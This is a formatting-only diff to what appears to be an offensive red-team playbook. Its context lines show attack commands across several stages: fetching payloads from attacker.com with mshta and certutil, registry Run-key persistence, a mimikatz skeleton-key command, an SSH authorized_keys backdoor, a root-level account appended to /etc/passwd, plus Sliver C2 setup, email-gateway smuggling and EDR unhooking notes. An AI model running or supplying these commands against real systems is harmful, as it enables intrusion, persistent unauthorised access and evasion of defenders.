@@ -31,6 +31,7 @@ outputs: [persistence_mechanism, collected_data, exfiltrated_data]
 ## Initial Access
 
 ### Phishing Payloads
+
 ```bash
 # Office macro (VBA)
 # - AutoOpen/Document_Open trigger
@@ -52,6 +53,7 @@ mshta http://attacker.com/payload.hta
 ```
 
 ### Delivery Mechanisms
+
 ```
 # Smuggling past email gateways:
 # - Password-protected ZIP (password in email body)
@@ -63,6 +65,7 @@ mshta http://attacker.com/payload.hta
 ## Command & Control (C2)
 
 ### Infrastructure Setup
+
 ```bash
 # Sliver C2
 sliver-server
@@ -83,6 +86,7 @@ sliver-server
 ```
 
 ### C2 Communication Patterns
+
 ```
 # DNS over HTTPS (DoH) — blends with normal traffic
 # Domain fronting — SNI vs Host header mismatch
@@ -94,6 +98,7 @@ sliver-server
 ## Persistence
 
 ### Windows
+
 ```powershell
 # Registry Run keys
 reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "Update" /d "C:\path\payload.exe"
@@ -122,6 +127,7 @@ mimikatz "privilege::debug" "misc::skeleton"
 ```
 
 ### Linux
+
 ```bash
 # SSH authorized_keys
 echo "ssh-rsa AAAA... attacker" >> ~/.ssh/authorized_keys
@@ -196,6 +202,7 @@ echo 'root2:$(openssl passwd pass):0:0::/root:/bin/bash' >> /etc/passwd
 ## Defense Evasion
 
 ### EDR Bypass
+
 ```
 # Unhooking ntdll.dll
 # 1. Map fresh copy of ntdll from disk
@@ -222,6 +229,7 @@ echo 'root2:$(openssl passwd pass):0:0::/root:/bin/bash' >> /etc/passwd
 ```
 
 ### Living Off the Land (LOLBins)
+
 ```powershell
 # Download
 certutil -urlcache -split -f http://attacker.com/payload.exe C:\temp\payload.exe
